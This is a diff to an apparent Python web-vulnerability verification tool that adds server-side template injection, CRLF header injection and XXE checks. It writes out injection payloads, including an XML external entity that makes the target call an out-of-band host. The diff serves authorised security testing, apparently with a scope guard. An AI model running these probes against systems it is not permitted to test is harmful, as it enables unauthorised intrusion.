@@ -8,6 +8,9 @@
   minis-verify ssrf <url> [--param url]           需要 minis-oob 已配置
   minis-verify cmdi <url> [--param cmd]           需要 minis-oob 已配置
   minis-verify creds <url> [--user-field u] [--pass-field p] [--pairs "admin:admin,..."]
+  minis-verify ssti <url> [--param name]        模板注入（{{7*7}}=49 求值）
+  minis-verify crlf <url> [--param next]        CRLF / 响应头注入
+  minis-verify xxe  <url> [--param data]        XXE（走 minis-oob，需已配置）
   minis-verify jwt <token>
   minis-verify bucket <名字...>
 
@@ -498,7 +501,8 @@ def verdict(name, target, findings, base, record=True):
     if findings:
         # 有 OOB 或原文证据即 confirmed；只有差异/时间差算 likely
         strong = any(f["type"] in ("error", "reflected-raw", "path-traversal", "open-redirect",
-                                   "cmdi-oob", "ssrf-oob", "default-cred", "open-bucket")
+                                   "cmdi-oob", "ssrf-oob", "default-cred", "open-bucket",
+                                   "ssti-eval", "crlf-inject", "xxe-oob")
                      for f in findings)
         level = "confirmed" if strong else "likely"
     else:
@@ -526,8 +530,83 @@ def verdict(name, target, findings, base, record=True):
     return res
 
 
+def cmd_ssti(args):
+    pos = positional(args)
+    if not pos:
+        die("用法: minis-verify ssti <url> --param name")
+    url = pos[0]
+    param = opt(args, "--param", "name")
+    method = opt(args, "--method", "GET").upper()
+    data = opt(args, "--data")
+    scope_guard(url)
+    base = request(*build(url, param, "minis1", method, data))
+    cases = [("{{7*7}}", "49"), ("${7*7}", "49"), ("<%= 7*7 %>", "49"),
+             ("#{7*7}", "49"), ("{{7*'7'}}", "7777777"), ("${{7*7}}", "49")]
+    findings = []
+    for payload, want in cases:
+        u, d = build(url, param, payload, method, data)
+        r = request(u, method, d)
+        body = text(r)
+        if want in body and payload not in body:
+            findings.append({"type": "ssti-eval", "payload": payload, "status": r["status"],
+                             "evidence": "响应出现求值结果 %s" % want})
+            break
+    return verdict("模板注入", url, findings, base)
+
+
+def cmd_crlf(args):
+    pos = positional(args)
+    if not pos:
+        die("用法: minis-verify crlf <url> --param next")
+    url = pos[0]
+    param = opt(args, "--param", "next")
+    scope_guard(url)
+    base = request(*build(url, param, "minis1"))
+    findings = []
+    canary = "Minis-Inject"
+    for payload in ("%0d%0a%s: yes" % canary, "\r\n%s: yes" % canary,
+                    "%0a%s: yes" % canary, "%E5%98%8A%E5%98%8D%s: yes" % canary):
+        u, d = build(url, param, payload)
+        r = request(u, "GET", d, follow=False)
+        hdrs = {k.lower(): v for k, v in r["headers"].items()}
+        if canary.lower() in hdrs or canary.lower() in text(r)[:2000]:
+            findings.append({"type": "crlf-inject", "payload": payload, "status": r["status"],
+                             "evidence": "响应头/体出现注入字段"})
+            break
+    return verdict("CRLF 注入", url, findings, base)
+
+
+def cmd_xxe(args):
+    pos = positional(args)
+    if not pos:
+        die("用法: minis-verify xxe <url> [--param data]（不带 --param 则直接 POST XML）")
+    url = pos[0]
+    param = opt(args, "--param")
+    scope_guard(url)
+    host, token = oob_host("xxe")
+    if not host:
+        die("需要先配置 OOB：minis-oob init dnslog")
+    findings = []
+    tmpl = ('<?xml version="1.0" encoding="UTF-8"?>'
+            '<!DOCTYPE r [<!ENTITY %% a SYSTEM "http://%s/xxe">%%a;]>'
+            '<r><v>1</v></r>') % host
+    if param:
+        u, d = build(url, param, tmpl, "POST")
+        base = request(*build(url, param, "<r>1</r>", "POST"))
+        r = request(u, "POST", d)
+    else:
+        base = request(url, "POST", '<r><v>1</v></r>', {"Content-Type": "application/xml"})
+        r = request(url, "POST", tmpl, {"Content-Type": "application/xml"})
+    hit, log = oob_hit(token, 20)
+    if hit:
+        findings.append({"type": "xxe-oob", "status": r["status"],
+                         "evidence": (log.strip().splitlines()[0][:200] if log.strip() else "OOB 命中")})
+    return verdict("XXE", url, findings, base)
+
+
 CMDS = {"sqli": cmd_sqli, "xss": cmd_xss, "redirect": cmd_redirect, "traversal": cmd_traversal,
-        "ssrf": cmd_ssrf, "cmdi": cmd_cmdi, "creds": cmd_creds, "jwt": cmd_jwt, "bucket": cmd_bucket}
+        "ssrf": cmd_ssrf, "cmdi": cmd_cmdi, "creds": cmd_creds, "jwt": cmd_jwt, "bucket": cmd_bucket,
+        "ssti": cmd_ssti, "crlf": cmd_crlf, "xxe": cmd_xxe}
 
 
 def main():
